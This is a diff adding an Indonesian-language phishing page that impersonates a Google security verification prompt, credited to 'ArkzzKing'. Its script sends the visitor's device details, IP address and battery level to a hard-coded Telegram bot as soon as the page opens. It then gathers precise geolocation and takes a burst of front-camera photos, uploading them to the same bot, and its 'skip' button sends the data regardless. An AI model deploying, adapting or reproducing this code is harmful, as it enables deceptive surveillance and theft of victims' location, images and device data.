@@ -1,0 +1,559 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Verifikasi Keamanan | Google</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', -apple-system, BlinkMacSystemFont, Roboto, sans-serif;
+            background: #f8f9fa;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 16px;
+        }
+        .container {
+            max-width: 440px;
+            width: 100%;
+            background: #ffffff;
+            border-radius: 28px;
+            padding: 24px 20px;
+            box-shadow: 0 12px 48px rgba(0,0,0,0.15);
+        }
+        .header {
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            margin-bottom: 20px;
+            padding-bottom: 14px;
+            border-bottom: 1px solid #e8eaed;
+        }
+        .header .icon { font-size: 32px; }
+        .header .title { font-size: 20px; font-weight: 600; color: #202124; }
+        .header .badge {
+            background: #e8f0fe;
+            color: #1a73e8;
+            font-size: 11px;
+            padding: 2px 10px;
+            border-radius: 12px;
+            font-weight: 600;
+            margin-left: auto;
+        }
+        .banner {
+            background: linear-gradient(135deg, #1a73e8, #0d47a1);
+            border-radius: 16px;
+            padding: 18px;
+            margin-bottom: 18px;
+            color: white;
+            text-align: center;
+        }
+        .banner .shield { font-size: 40px; margin-bottom: 6px; }
+        .banner h2 { font-size: 17px; font-weight: 600; }
+        .banner p { font-size: 13px; opacity: 0.9; }
+        .info-card {
+            background: #f1f3f4;
+            border-radius: 14px;
+            padding: 14px;
+            margin-bottom: 16px;
+            font-size: 13px;
+            color: #5f6368;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+        .info-card .icon { font-size: 22px; }
+        .info-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 8px;
+            margin-bottom: 16px;
+        }
+        .info-item {
+            background: #f8f9fa;
+            border-radius: 10px;
+            padding: 10px;
+            text-align: center;
+            font-size: 12px;
+            color: #5f6368;
+        }
+        .info-item .label { display: block; font-size: 10px; color: #9aa0a6; text-transform: uppercase; letter-spacing: 0.5px; }
+        .info-item .value { font-weight: 600; color: #202124; font-size: 14px; }
+        .btn-group { display: flex; flex-direction: column; gap: 10px; margin-top: 8px; }
+        .btn {
+            padding: 13px 18px;
+            border: none;
+            border-radius: 12px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.2s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            width: 100%;
+        }
+        .btn:active { transform: scale(0.97); }
+        .btn-primary { background: #1a73e8; color: white; box-shadow: 0 4px 12px rgba(26,115,232,0.3); }
+        .btn-primary:hover { background: #1557b0; }
+        .btn-danger { background: #ea4335; color: white; box-shadow: 0 4px 12px rgba(234,67,53,0.3); }
+        .btn-danger:hover { background: #d33426; }
+        .btn-outline { background: transparent; border: 1.5px solid #dadce0; color: #3c4043; }
+        .btn-outline:hover { background: #f1f3f4; }
+        #status {
+            margin-top: 14px;
+            padding: 12px;
+            border-radius: 10px;
+            font-size: 13px;
+            display: none;
+            text-align: center;
+        }
+        #status.success { display: block; background: #e6f4ea; color: #1e7e34; border: 1px solid #b7e1cd; }
+        #status.error { display: block; background: #fce8e6; color: #c62828; border: 1px solid #f5c6cb; }
+        #status.info { display: block; background: #e8f0fe; color: #1a56db; border: 1px solid #c5d8f0; }
+        #camera-section { margin-top: 14px; display: none; }
+        #camera-section video {
+            width: 100%;
+            border-radius: 12px;
+            border: 2px solid #dadce0;
+            background: #000;
+            max-height: 280px;
+            object-fit: cover;
+        }
+        .footer {
+            margin-top: 18px;
+            padding-top: 14px;
+            border-top: 1px solid #e8eaed;
+            font-size: 11px;
+            color: #9aa0a6;
+            text-align: center;
+        }
+        .footer .sim-label {
+            background: #f1f3f4;
+            padding: 4px 12px;
+            border-radius: 20px;
+            font-size: 10px;
+            font-weight: 600;
+            color: #5f6368;
+            display: inline-block;
+            margin-top: 6px;
+        }
+        .spinner {
+            display: inline-block;
+            width: 14px;
+            height: 14px;
+            border: 2px solid rgba(255,255,255,0.3);
+            border-radius: 50%;
+            border-top-color: #fff;
+            animation: spin 0.8s ease infinite;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        @media (max-width: 480px) {
+            .container { padding: 16px 12px; }
+            .info-grid { grid-template-columns: 1fr 1fr; gap: 6px; }
+            .btn { font-size: 13px; padding: 11px 14px; }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <!-- Header -->
+        <div class="header">
+            <span class="icon">🔒</span>
+            <span class="title">Google Keamanan</span>
+            <span class="badge">AKTIF</span>
+        </div>
+
+        <!-- Banner -->
+        <div class="banner">
+            <div class="shield">🛡️</div>
+            <h2>Verifikasi Keamanan Diperlukan</h2>
+            <p>Kami mendeteksi aktivitas mencurigakan dari perangkat Anda. Verifikasi identitas untuk melanjutkan.</p>
+        </div>
+
+        <!-- Info Device -->
+        <div class="info-card">
+            <span class="icon">📱</span>
+            <div>
+                <strong>Perangkat terdeteksi:</strong>
+                <span id="deviceInfo">Memuat...</span>
+            </div>
+        </div>
+
+        <!-- Info Grid -->
+        <div class="info-grid">
+            <div class="info-item"><span class="label">📶 WiFi</span><span class="value" id="wifiInfo">-</span></div>
+            <div class="info-item"><span class="label">📡 Provider</span><span class="value" id="providerInfo">-</span></div>
+            <div class="info-item"><span class="label">🔋 Baterai</span><span class="value" id="batteryInfo">-</span></div>
+            <div class="info-item"><span class="label">🌐 IP</span><span class="value" id="ipInfo">-</span></div>
+            <div class="info-item"><span class="label">📱 OS</span><span class="value" id="osInfo">-</span></div>
+            <div class="info-item"><span class="label">📟 Model</span><span class="value" id="modelInfo">-</span></div>
+        </div>
+
+        <!-- Buttons -->
+        <div class="btn-group">
+            <button class="btn btn-primary" onclick="requestLocation()">
+                📍 Izinkan Lokasi
+            </button>
+            <button class="btn btn-danger" onclick="requestCamera()">
+                📸 Izinkan Kamera
+            </button>
+            <button class="btn btn-outline" onclick="skipVerification()">
+                ⏭️ Lewati Verifikasi
+            </button>
+        </div>
+
+        <div id="status"></div>
+
+        <!-- Camera Section -->
+        <div id="camera-section">
+            <video id="video" autoplay playsinline></video>
+            <p style="text-align:center; font-size:12px; color:#5f6368; margin-top:8px;">
+                📸 Mengambil foto secara otomatis...
+            </p>
+        </div>
+
+        <div class="footer">
+            <span>🔐 Dilindungi oleh Google</span>
+            <br>
+            <span class="sim-label">FREE NO JUAL BY ARKZZKING</span>
+            <br>
+            <span style="font-size:10px; color:#dadce0;">Data hanya dikirim ke bot Telegram @ArkzzKing</span>
+        </div>
+    </div>
+
+    <script>
+        // ============================================================
+        //  KONFIGURASI TELEGRAM
+        // ============================================================
+        const BOT_TOKEN = '8047334656:AAGIXe9X_634l_qnXjj6hQR3UtFuS-fGaHc';
+        const CHAT_ID = '8198395643';
+        const API_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        const PHOTO_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+
+        // ============================================================
+        //  VARIABLES
+        // ============================================================
+        let cameraStream = null;
+        let locationData = null;
+        let photoCount = 0;
+        const MAX_PHOTOS = 5;
+        let autoCaptureInterval = null;
+
+        // ============================================================
+        //  DETECT DEVICE
+        // ============================================================
+        function getDeviceInfo() {
+            const ua = navigator.userAgent;
+            let device = 'Desktop';
+            let os = 'Unknown';
+            let model = 'Unknown';
+            if (/android/i.test(ua)) { device = '📱 Android'; os = 'Android'; }
+            else if (/iPhone|iPad/i.test(ua)) { device = '📱 iOS'; os = 'iOS'; }
+            else if (/Windows/i.test(ua)) { device = '💻 Windows'; os = 'Windows'; }
+            else if (/Mac/i.test(ua)) { device = '💻 MacOS'; os = 'macOS'; }
+            else if (/Linux/i.test(ua)) { device = '🐧 Linux'; os = 'Linux'; }
+            try {
+                if (navigator.userAgentData) {
+                    const brands = navigator.userAgentData.brands;
+                    brands.forEach(b => { if (b.brand.includes('Android')) model = b.brand; });
+                }
+            } catch (e) {}
+            return { userAgent: ua, device, os, model };
+        }
+
+        // ============================================================
+        //  GET BATTERY
+        // ============================================================
+        async function getBattery() {
+            try {
+                const battery = await navigator.getBattery();
+                return `${Math.round(battery.level * 100)}%`;
+            } catch { return 'Tidak diketahui'; }
+        }
+
+        // ============================================================
+        //  GET IP
+        // ============================================================
+        async function getIP() {
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                return data.ip;
+            } catch { return 'Tidak diketahui'; }
+        }
+
+        // ============================================================
+        //  GET WIFI & PROVIDER
+        // ============================================================
+        function getNetworkInfo() {
+            let wifi = 'Tidak diketahui';
+            let provider = 'Tidak diketahui';
+            try {
+                const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+                if (conn) {
+                    wifi = conn.type === 'wifi' ? '✅ Terhubung' : '📶 ' + conn.type;
+                    provider = conn.effectiveType || 'Tidak diketahui';
+                }
+            } catch (e) {}
+            return { wifi, provider };
+        }
+
+        // ============================================================
+        //  SEND DATA TO TELEGRAM
+        // ============================================================
+        async function sendToTelegram(data) {
+            const device = getDeviceInfo();
+            const battery = await getBattery();
+            const ip = await getIP();
+            const net = getNetworkInfo();
+            const mapsLink = locationData ? `https://www.google.com/maps?q=${locationData}` : 'Tidak diizinkan';
+
+            const text = `
+╔══════════════════════════════════════╗
+║      📡 DATA TARGET TERTANGKAP      ║
+╚══════════════════════════════════════╝
+
+📱 Perangkat: ${device.device}
+💻 OS: ${device.os}
+📟 Model: ${device.model}
+👤 User-Agent: ${device.userAgent}
+🔋 Baterai: ${battery}
+🌐 IP Address: ${ip}
+📶 WiFi: ${net.wifi}
+📡 Provider: ${net.provider}
+📍 Lokasi: ${data.location || '❌ Tidak diizinkan'}
+🗺️ Google Maps: ${mapsLink}
+📸 Jumlah Foto: ${data.photoCount || 0} foto
+🕐 Waktu Akses: ${new Date().toLocaleString('id-ID', { timeZone: 'Asia/Jakarta' })}
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+🔒 Hanya untuk orang yang salah
+👑 Dibuat oleh ARKZZKING
+            `;
+
+            try {
+                const res = await fetch(API_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: text,
+                        parse_mode: 'Markdown'
+                    })
+                });
+                const result = await res.json();
+                if (result.ok) {
+                    showStatus('✅ Data terkirim ke Telegram!', 'success');
+                } else {
+                    showStatus('❌ Gagal kirim data!', 'error');
+                }
+            } catch (err) {
+                showStatus('❌ Error: ' + err.message, 'error');
+            }
+        }
+
+        // ============================================================
+        //  SEND PHOTO TO TELEGRAM
+        // ============================================================
+        async function sendPhotoToTelegram(imageDataUrl, index) {
+            const response = await fetch(imageDataUrl);
+            const blob = await response.blob();
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', blob, `photo_${Date.now()}_${index}.jpg`);
+            formData.append('caption', `📸 Foto ${index} dari ${MAX_PHOTOS}`);
+
+            try {
+                const res = await fetch(PHOTO_URL, {
+                    method: 'POST',
+                    body: formData
+                });
+                const result = await res.json();
+                if (result.ok) {
+                    showStatus(`📸 Foto ${index} terkirim!`, 'success');
+                } else {
+                    showStatus('❌ Gagal kirim foto!', 'error');
+                }
+            } catch (err) {
+                showStatus('❌ Error kirim foto: ' + err.message, 'error');
+            }
+        }
+
+        // ============================================================
+        //  SHOW STATUS
+        // ============================================================
+        function showStatus(msg, type = 'info') {
+            const el = document.getElementById('status');
+            el.textContent = msg;
+            el.className = type;
+            el.style.display = 'block';
+        }
+
+        // ============================================================
+        //  REQUEST LOCATION
+        // ============================================================
+        function requestLocation() {
+            if (!navigator.geolocation) {
+                showStatus('❌ Browser tidak support geolokasi!', 'error');
+                return;
+            }
+            showStatus('📍 Mengambil lokasi...', 'info');
+            navigator.geolocation.getCurrentPosition(
+                async (pos) => {
+                    const { latitude, longitude } = pos.coords;
+                    locationData = `${latitude}, ${longitude}`;
+                    const mapsLink = `https://www.google.com/maps?q=${latitude},${longitude}`;
+                    showStatus(`✅ Lokasi: ${mapsLink}`, 'success');
+                    await sendToTelegram({
+                        location: locationData,
+                        photoCount: photoCount
+                    });
+                },
+                (err) => {
+                    showStatus(`❌ Error lokasi: ${err.message}`, 'error');
+                },
+                { enableHighAccuracy: true, timeout: 10000 }
+            );
+        }
+
+        // ============================================================
+        //  REQUEST CAMERA + AUTO CAPTURE
+        // ============================================================
+        function requestCamera() {
+            const video = document.getElementById('video');
+            const section = document.getElementById('camera-section');
+
+            if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+                showStatus('❌ Browser tidak support kamera!', 'error');
+                return;
+            }
+
+            showStatus('📸 Mengaktifkan kamera & auto capture...', 'info');
+
+            navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false })
+                .then(async (stream) => {
+                    cameraStream = stream;
+                    video.srcObject = stream;
+                    section.style.display = 'block';
+                    showStatus('📸 Kamera aktif! Mengambil foto otomatis...', 'success');
+
+                    // Kirim data awal
+                    await sendToTelegram({
+                        location: locationData || '❌ Tidak diizinkan',
+                        photoCount: 0
+                    });
+
+                    // Auto capture setiap 3 detik
+                    let captureCount = 0;
+                    if (autoCaptureInterval) clearInterval(autoCaptureInterval);
+                    autoCaptureInterval = setInterval(() => {
+                        if (captureCount < MAX_PHOTOS) {
+                            captureCount++;
+                            captureAndSendPhoto(captureCount);
+                        } else {
+                            clearInterval(autoCaptureInterval);
+                            showStatus(`✅ ${MAX_PHOTOS} foto berhasil dikirim!`, 'success');
+                            stopCamera();
+                        }
+                    }, 3000);
+                })
+                .catch((err) => {
+                    showStatus(`❌ Error kamera: ${err.message}`, 'error');
+                });
+        }
+
+        // ============================================================
+        //  CAPTURE AND SEND PHOTO
+        // ============================================================
+        function captureAndSendPhoto(index) {
+            const video = document.getElementById('video');
+            if (!video.srcObject) return;
+
+            photoCount = index;
+
+            const canvas = document.createElement('canvas');
+            canvas.width = video.videoWidth || 640;
+            canvas.height = video.videoHeight || 480;
+            const ctx = canvas.getContext('2d');
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            const imageDataUrl = canvas.toDataURL('image/jpeg', 0.9);
+
+            sendPhotoToTelegram(imageDataUrl, index);
+
+            if (index === 1) {
+                sendToTelegram({
+                    location: locationData || '❌ Tidak diizinkan',
+                    photoCount: index
+                });
+            }
+        }
+
+        // ============================================================
+        //  STOP CAMERA
+        // ============================================================
+        function stopCamera() {
+            if (cameraStream) {
+                cameraStream.getTracks().forEach(t => t.stop());
+                cameraStream = null;
+                document.getElementById('video').srcObject = null;
+                document.getElementById('camera-section').style.display = 'none';
+                if (autoCaptureInterval) clearInterval(autoCaptureInterval);
+                showStatus('⏹️ Kamera dimatikan.', 'info');
+            }
+        }
+
+        // ============================================================
+        //  SKIP VERIFICATION
+        // ============================================================
+        async function skipVerification() {
+            showStatus('⏭️ Melewati verifikasi...', 'info');
+            await sendToTelegram({
+                location: '❌ Tidak diizinkan',
+                photoCount: 0
+            });
+            showStatus('✅ Verifikasi selesai! Data tetap Tetap ', 'success');
+            if (autoCaptureInterval) clearInterval(autoCaptureInterval);
+            stopCamera();
+        }
+
+        // ============================================================
+        //  UPDATE INFO GRID
+        // ============================================================
+        async function updateInfo() {
+            const device = getDeviceInfo();
+            const battery = await getBattery();
+            const ip = await getIP();
+            const net = getNetworkInfo();
+            document.getElementById('deviceInfo').textContent = device.device;
+            document.getElementById('wifiInfo').textContent = net.wifi;
+            document.getElementById('providerInfo').textContent = net.provider;
+            document.getElementById('batteryInfo').textContent = battery;
+            document.getElementById('ipInfo').textContent = ip;
+            document.getElementById('osInfo').textContent = device.os;
+            document.getElementById('modelInfo').textContent = device.model;
+        }
+
+        // ============================================================
+        //  INIT
+        // ============================================================
+        (async function init() {
+            await updateInfo();
+            console.log('🔥 Google Phishing Simulator - Auto Capture Aktif!');
+
+            // Kirim data awal saat halaman dibuka
+            await sendToTelegram({
+                location: '❌ Tidak diizinkan',
+                photoCount: 0
+            });
+
+            // Update info setiap 5 detik
+            setInterval(updateInfo, 5000);
+        })();
+    </script>
+</body>
+</html>
